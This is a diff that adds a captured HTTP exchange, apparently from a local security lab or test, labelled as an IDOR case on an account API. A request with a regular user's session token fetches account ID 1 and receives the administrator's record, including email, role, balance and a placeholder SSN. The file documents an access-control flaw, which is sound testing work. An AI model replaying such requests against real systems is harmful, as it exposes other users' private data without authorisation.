@@ -1,0 +1,22 @@
+======================================================================
+pair-02_idor_account_api
+======================================================================
+
+--- REQUEST ---
+GET /api/account/1 HTTP/1.1
+Host: 127.0.0.1:5000
+Connection: close
+Cookie: session_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjMsInVzZXJuYW1lIjoiYm9iIiwicm9sZSI6InVzZXIiLCJpYXQiOjE3OTU5NTQwODl9.gGkt_TW8SDQfAq6NU0MYSLTBId2JGsVhpSuIeUwyCa0
+
+
+
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sun, 29 Nov 2026 12:08:09 GMT
+Content-Type: application/json
+Content-Length: 143
+Connection: close
+
+{"balance":500000,"email":"admin@finwise.local","full_name":"Site Administrator","id":1,"role":"admin","ssn":"000-00-0001","username":"admin"}
+
